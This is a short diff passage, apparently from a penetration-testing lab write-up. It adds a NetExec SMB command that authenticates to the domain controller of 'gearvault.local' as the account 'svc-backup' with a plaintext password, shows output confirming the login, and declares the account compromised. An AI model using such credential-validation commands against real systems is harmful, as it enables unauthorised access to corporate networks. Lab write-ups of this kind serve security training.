@@ -988,5 +988,10 @@ PS C:\IT\Tools>
 Ill use this on the backup account
 
 ```python
-
+❯❯❯ nxc smb dc01.gearvault.local -u svc-backup -p 'Backup#Svc2026'
+SMB         10.0.0.4        445    DC01             [*] Windows 11 / Server 2025 Build 26100 x64 (name:DC01) (domain:gearvault.local) (signing:True) (SMBv1:False) (Null Auth:True) (DC:True)
+SMB         10.0.0.4        445    DC01             [+] gearvault.local\svc-backup:Backup#Svc2026
 ```
+
+Now this account is enabled, and now compromised!
+
